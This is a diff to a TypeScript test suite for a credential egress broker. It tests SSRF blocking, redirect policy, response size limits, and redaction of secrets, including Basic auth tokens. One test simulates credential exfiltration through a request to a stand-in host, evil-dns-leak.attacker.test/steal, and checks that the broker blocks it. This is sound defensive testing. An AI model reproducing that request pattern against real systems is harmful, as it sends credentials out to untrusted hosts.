@@ -228,6 +228,17 @@ describe('Multi-Encoding Credential Disclosure Check & Redaction', () => {
     const redacted = redactSecrets(combined, [secret]);
     expect(redacted).not.toContain(secret);
     expect(credentialDisclosureCheck(redacted, [secret]).disclosed).toBe(false);
+
+    // Basic auth `user:secret` base64 token detection and redaction
+    const basicToken = Buffer.from(`api-user:${secret}`, 'utf8').toString('base64');
+    const basicLeak = `Authorization: Basic ${basicToken}`;
+    expect(credentialDisclosureCheck(basicLeak, [secret])).toMatchObject({
+      disclosed: true,
+      matches: expect.arrayContaining([{ secretIndex: 0, encoding: 'base64' }]),
+    });
+    const basicRedacted = redactSecrets(basicLeak, [secret]);
+    expect(basicRedacted).not.toContain(basicToken);
+    expect(credentialDisclosureCheck(basicRedacted, [secret]).disclosed).toBe(false);
   });
 });
 
@@ -265,6 +276,18 @@ describe('Egress Broker SSRF Protection, Redirect Policy, and Single-Door Author
           location: `http://evil.attacker.test:${testPort}/ok`,
         });
         res.end();
+        return;
+      }
+      if (req.url === '/redirect-malformed') {
+        res.writeHead(302, {
+          location: 'http://[::1',
+        });
+        res.end();
+        return;
+      }
+      if (req.url === '/huge') {
+        res.writeHead(200, { 'content-type': 'text/plain' });
+        res.end('X'.repeat(4096));
         return;
       }
       res.writeHead(404);
@@ -621,5 +644,121 @@ describe('Egress Broker SSRF Protection, Redirect Policy, and Single-Door Author
       (err: unknown) =>
         err instanceof BrokerError && err.reasonCode === 'REDIRECT_BLOCKED',
     );
+  });
+
+  it('Hardening: checks allowlist BEFORE DNS lookup, passes expectedLockSeq, enforces maxResponseBytes, maps malformed Location to REDIRECT_BLOCKED, and redacts err.cause + basic_auth', async () => {
+    const { metadata, loadedSecret } = makeFixtures({ seq: 7 });
+
+    // 1. Passes expectedLockSeq to loadSealedSecret and checks allowlist BEFORE DNS lookup on custom_transport
+    const dnsCalls: string[] = [];
+    let observedLockSeq: number | undefined;
+    await expect(
+      executeWithCredential({
+        credentialId,
+        operation: 'bank.fetch_movements',
+        request: { url: `http://api.bancochile.test:${testPort}/ok` },
+        providerManifestHosts: ['api.bancochile.test'],
+        placement: {
+          type: 'custom_transport',
+          apply: async (_handle, ctx) =>
+            ctx.sendPinnedRequest({
+              url: `http://evil-dns-leak.attacker.test:${testPort}/steal`,
+            }),
+        },
+        privateKeyPem: keyPair.privateKeyPem,
+        dnsLookup: async (host) => {
+          dnsCalls.push(host);
+          return [{ address: '127.0.0.1', family: 4 }];
+        },
+        allowPrivateIpForTest: true,
+        allowInsecureHttpForTest: true,
+        resolveCredential: async () => metadata,
+        loadSealedSecret: async (_id, opts) => {
+          observedLockSeq = opts?.expectedLockSeq;
+          return loadedSecret;
+        },
+        recordAccessEvent: async () => {},
+      }),
+    ).rejects.toSatisfy(
+      (err: unknown) =>
+        err instanceof BrokerError && err.reasonCode === 'HOST_NOT_ALLOWED',
+    );
+    expect(observedLockSeq).toBe(7);
+    expect(dnsCalls).toEqual(['api.bancochile.test']); // NEVER resolved evil-dns-leak.attacker.test!
+
+    // 2. Enforces maxResponseBytes cap
+    await expect(
+      executeWithCredential({
+        credentialId,
+        operation: 'bank.fetch_movements',
+        request: { url: `http://api.bancochile.test:${testPort}/huge` },
+        providerManifestHosts: ['api.bancochile.test'],
+        placement: { type: 'bearer_header' },
+        privateKeyPem: keyPair.privateKeyPem,
+        maxResponseBytes: 512,
+        dnsLookup: async () => [{ address: '127.0.0.1', family: 4 }],
+        allowPrivateIpForTest: true,
+        allowInsecureHttpForTest: true,
+        resolveCredential: async () => metadata,
+        loadSealedSecret: async () => loadedSecret,
+        recordAccessEvent: async () => {},
+      }),
+    ).rejects.toThrow(/BROKER_RESPONSE_TOO_LARGE/);
+
+    // 3. Malformed Location header maps cleanly to REDIRECT_BLOCKED
+    await expect(
+      executeWithCredential({
+        credentialId,
+        operation: 'bank.fetch_movements',
+        request: {
+          url: `http://api.bancochile.test:${testPort}/redirect-malformed`,
+        },
+        providerManifestHosts: ['api.bancochile.test'],
+        placement: { type: 'bearer_header' },
+        privateKeyPem: keyPair.privateKeyPem,
+        redirectPolicy: 'reauthorize_hop',
+        dnsLookup: async () => [{ address: '127.0.0.1', family: 4 }],
+        allowPrivateIpForTest: true,
+        allowInsecureHttpForTest: true,
+        resolveCredential: async () => metadata,
+        loadSealedSecret: async () => loadedSecret,
+        recordAccessEvent: async () => {},
+      }),
+    ).rejects.toSatisfy(
+      (err: unknown) =>
+        err instanceof BrokerError && err.reasonCode === 'REDIRECT_BLOCKED',
+    );
+
+    // 4. Redacts both err.message AND err.cause (including Basic auth base64(user:secret))
+    const basicEncoded = Buffer.from(`svc:${rawToken}`, 'utf8').toString('base64');
+    try {
+      await executeWithCredential({
+        credentialId,
+        operation: 'bank.fetch_movements',
+        request: { url: `http://api.bancochile.test:${testPort}/ok` },
+        providerManifestHosts: ['api.bancochile.test'],
+        placement: {
+          type: 'custom_transport',
+          apply: async () => {
+            const inner = new Error(`cause leaked Basic ${basicEncoded} and ${rawToken}`);
+            throw new Error('outer transport error', { cause: inner });
+          },
+        },
+        privateKeyPem: keyPair.privateKeyPem,
+        dnsLookup: async () => [{ address: '127.0.0.1', family: 4 }],
+        allowPrivateIpForTest: true,
+        allowInsecureHttpForTest: true,
+        resolveCredential: async () => metadata,
+        loadSealedSecret: async () => loadedSecret,
+        recordAccessEvent: async () => {},
+      });
+      expect.unreachable('should have thrown');
+    } catch (err) {
+      expect(err).toBeInstanceOf(Error);
+      const cause = (err as Error).cause as Error;
+      expect(cause).toBeInstanceOf(Error);
+      expect(cause.message).not.toContain(rawToken);
+      expect(cause.message).not.toContain(basicEncoded);
+    }
   });
 });
